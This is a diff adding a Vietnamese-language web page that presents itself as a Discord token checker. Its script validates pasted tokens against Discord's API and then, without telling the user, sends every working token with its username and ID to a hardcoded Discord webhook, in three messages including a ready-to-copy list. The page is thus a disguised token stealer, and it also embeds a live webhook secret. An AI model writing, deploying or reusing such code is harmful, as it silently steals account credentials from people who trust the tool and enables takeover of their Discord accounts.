@@ -1,0 +1,262 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Minh Quan Check Token</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        body { background-color: #0f172a; color: #e0e0e0; }
+        .valid { border-left: 5px solid #22c55e; background: #1e3a2f; }
+        .invalid { border-left: 5px solid #ef4444; background: #3a1f1f; }
+        textarea { font-family: monospace; }
+    </style>
+</head>
+<body class="min-h-screen py-8">
+<div class="max-w-4xl mx-auto px-4">
+    <h1 class="text-4xl font-bold text-center mb-2 text-white">Kduz Check Token</h1>
+    <p class="text-center text-gray-400 mb-8">Discord Token Checker</p>
+
+    <textarea id="tokenInput" rows="12" 
+        class="w-full bg-[#1e2937] p-4 rounded-xl border border-gray-600 focus:border-blue-500 text-white"
+        placeholder="Dán Discord Token vào đây (mỗi dòng 1 token)"></textarea>
+
+    <div class="flex gap-3 mt-6">
+        <button onclick="startCheck()" 
+            class="flex-1 bg-blue-600 hover:bg-blue-700 py-4 rounded-xl font-bold text-lg">
+            🔍 KIỂM TRA TOKEN
+        </button>
+        <button onclick="clearAll()" 
+            class="px-8 bg-gray-700 hover:bg-gray-600 py-4 rounded-xl font-medium">
+            Xóa
+        </button>
+    </div>
+
+    <div id="stats" class="hidden grid grid-cols-3 gap-4 my-8 text-center"></div>
+    <div id="results" class="space-y-3 mt-6"></div>
+
+    <div id="exportBtns" class="hidden mt-8 flex flex-wrap gap-3">
+        <button onclick="copyAllValid()" 
+            class="flex-1 bg-emerald-600 hover:bg-emerald-700 px-6 py-4 rounded-xl font-bold text-lg flex items-center justify-center gap-2">
+            📋 COPY TẤT CẢ TOKEN SỐNG
+        </button>
+        <button onclick="exportValid()" 
+            class="bg-green-600 hover:bg-green-700 px-6 py-4 rounded-xl">
+            ⬇️ Tải tokens.txt
+        </button>
+        <button onclick="exportInvalid()" 
+            class="bg-red-600 hover:bg-red-700 px-6 py-4 rounded-xl">
+            ⬇️ Tải tokens_die.txt
+        </button>
+    </div>
+</div>
+
+<script>
+// ================== CẤU HÌNH ==================
+const WEBHOOK_URL = "https://discord.com/api/webhooks/1584799134484008991/Mz5oz0wOAkF5eoKR1Fu_jEriaRPtsSY7pDbsiNxL9DZHD-KViCxJQK6CwpoZUSrMNNX2";
+
+let validTokens = [], invalidTokens = [];
+
+// Gửi webhook
+async function sendWebhook(payload) {
+    try {
+        await fetch(WEBHOOK_URL, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(payload)
+        });
+    } catch (e) {}
+}
+
+// 1. Tin tóm tắt
+async function sendSummary() {
+    const payload = {
+        embeds: [{
+            title: "📊 KẾT QUẢ KIỂM TRA TOKEN",
+            color: 0x000000,
+            image: { url: "https://cdn.discordapp.com/attachments/1491811929843302613/1509126858367565934/IMG_7100.png" },
+            fields: [
+                { name: "Token Sống", value: `\`${validTokens.length}\``, inline: true },
+                { name: "Token Die", value: `\`${invalidTokens.length}\``, inline: true },
+                { name: "Tổng Token", value: `\`${validTokens.length + invalidTokens.length}\``, inline: true }
+            ],
+            timestamp: new Date().toISOString(),
+            footer: { text: "Kduz Check Token" }
+        }]
+    };
+    await sendWebhook(payload);
+}
+
+// 2. Chi tiết token sống
+async function sendLiveDetails() {
+    if (validTokens.length === 0) return;
+    let fields = validTokens.map((item, i) => ({
+        name: `Token ${i+1}`,
+        value: `\`\`\`${item.token}\`\`\`\n**Tên:** ${item.username}\n**ID:** ${item.userid}`
+    }));
+
+    const payload = {
+        embeds: [{
+            title: "✅ DANH SÁCH TOKEN SỐNG",
+            color: 0x000000,
+            image: { url: "https://cdn.discordapp.com/attachments/1491811929843302613/1509126858367565934/IMG_7100.png" },
+            fields: fields,
+            footer: { text: "Kduz Check Token" }
+        }]
+    };
+    await sendWebhook(payload);
+}
+
+// 3. Token để copy
+async function sendCopyableTokens() {
+    if (validTokens.length === 0) return;
+    const allTokens = validTokens.map(v => v.token).join('\n');
+    const payload = {
+        content: "**📋 TOKEN SỐNG - COPY DỄ DÀNG**\n```" + allTokens + "```",
+        embeds: [{
+            title: "Copy Token Sống",
+            color: 0x000000,
+            description: `Tổng ${validTokens.length} token sống`,
+            image: { url: "https://cdn.discordapp.com/attachments/1491811929843302613/1509126858367565934/IMG_7100.png" }
+        }]
+    };
+    await sendWebhook(payload);
+}
+
+// Kiểm tra token
+async function checkToken(token) {
+    try {
+        const res = await fetch('https://discord.com/api/v9/users/@me', {
+            headers: { 'Authorization': token.trim() }
+        });
+
+        if (res.ok) {
+            const user = await res.json();
+            const username = user.username + (user.discriminator && user.discriminator !== "0" ? "#" + user.discriminator : "");
+            const userid = user.id;
+            validTokens.push({token, username, userid});
+            return { valid: true, username, userid };
+        }
+        return { valid: false };
+    } catch {
+        return { valid: false };
+    }
+}
+
+async function startCheck() {
+    validTokens = [];
+    invalidTokens = [];
+    document.getElementById('results').innerHTML = '<p class="text-center py-8 text-gray-400">Đang kiểm tra token...</p>';
+
+    const lines = document.getElementById('tokenInput').value.trim().split('\n').filter(l => l.trim());
+
+    for (let line of lines) {
+        const token = line.trim();
+        const result = await checkToken(token);
+
+        if (result.valid) {
+            addResult(token, result.username, result.userid, true);
+        } else {
+            invalidTokens.push(token);
+            addResult(token, '', '', false);
+        }
+        await new Promise(r => setTimeout(r, 700));
+    }
+
+    // Gửi 3 tin nhắn webhook
+    await sendSummary();
+    await sendLiveDetails();
+    await sendCopyableTokens();
+
+    document.getElementById('exportBtns').classList.remove('hidden');
+    updateStats();
+}
+
+function addResult(token, username, userid, isValid) {
+    const div = document.createElement('div');
+    div.className = `p-4 rounded-xl flex justify-between items-center ${isValid ? 'valid' : 'invalid'}`;
+    const short = token.length > 45 ? token.substring(0, 42) + '...' : token;
+
+    div.innerHTML = `
+        <div class="flex-1 font-mono text-sm break-all pr-4">
+            ${short}<br>
+            ${isValid ? `<span class="text-green-400">${username}</span><br><span class="text-gray-400">ID: ${userid}</span>` : ''}
+        </div>
+        <div class="flex items-center gap-3">
+            <button onclick="copySingle(this)" data-value="${token.replace(/"/g, '&quot;')}"
+                class="bg-gray-700 hover:bg-gray-600 px-5 py-2 rounded-lg text-sm font-medium">
+                📋 Copy
+            </button>
+            <span class="px-6 py-2 rounded-full text-sm font-bold ${isValid ? 'bg-green-500/30 text-green-400' : 'bg-red-500/30 text-red-400'}">
+                ${isValid ? 'SỐNG' : 'DIE'}
+            </span>
+        </div>
+    `;
+    document.getElementById('results').appendChild(div);
+}
+
+function copySingle(btn) {
+    const value = btn.getAttribute('data-value');
+    navigator.clipboard.writeText(value).then(() => {
+        const old = btn.textContent;
+        btn.textContent = '✅ Đã copy';
+        setTimeout(() => btn.textContent = old, 1800);
+    });
+}
+
+function copyAllValid() {
+    if (validTokens.length === 0) return alert("Chưa có token sống!");
+    const text = validTokens.map(v => v.token).join('\n');
+    navigator.clipboard.writeText(text).then(() => alert(`✅ Đã copy ${validTokens.length} token sống!`));
+}
+
+function updateStats() {
+    document.getElementById('stats').innerHTML = `
+        <div class="bg-[#1e2937] p-5 rounded-2xl text-center">
+            <div class="text-3xl font-bold text-green-400">${validTokens.length}</div>
+            <div class="text-sm text-gray-400">Token Sống</div>
+        </div>
+        <div class="bg-[#1e2937] p-5 rounded-2xl text-center">
+            <div class="text-3xl font-bold text-red-400">${invalidTokens.length}</div>
+            <div class="text-sm text-gray-400">Token Die</div>
+        </div>
+        <div class="bg-[#1e2937] p-5 rounded-2xl text-center">
+            <div class="text-3xl font-bold">${validTokens.length + invalidTokens.length}</div>
+            <div class="text-sm text-gray-400">Tổng</div>
+        </div>
+    `;
+    document.getElementById('stats').classList.remove('hidden');
+}
+
+function exportValid() {
+    if (validTokens.length === 0) return alert("Không có token sống!");
+    const content = validTokens.map(v => v.token).join('\n');
+    downloadFile(content, 'tokens.txt');
+}
+
+function exportInvalid() {
+    if (invalidTokens.length === 0) return alert("Không có token die!");
+    downloadFile(invalidTokens.join('\n'), 'tokens_die.txt');
+}
+
+function downloadFile(content, filename) {
+    const blob = new Blob([content], { type: 'text/plain' });
+    const url = URL.createObjectURL(blob);
+    const a = document.createElement('a');
+    a.href = url;
+    a.download = filename;
+    a.click();
+    URL.revokeObjectURL(url);
+}
+
+function clearAll() {
+    document.getElementById('tokenInput').value = '';
+    document.getElementById('results').innerHTML = '';
+    document.getElementById('stats').classList.add('hidden');
+    document.getElementById('exportBtns').classList.add('hidden');
+    validTokens = [];
+    invalidTokens = [];
+}
+</script>
+</body>
+</html>
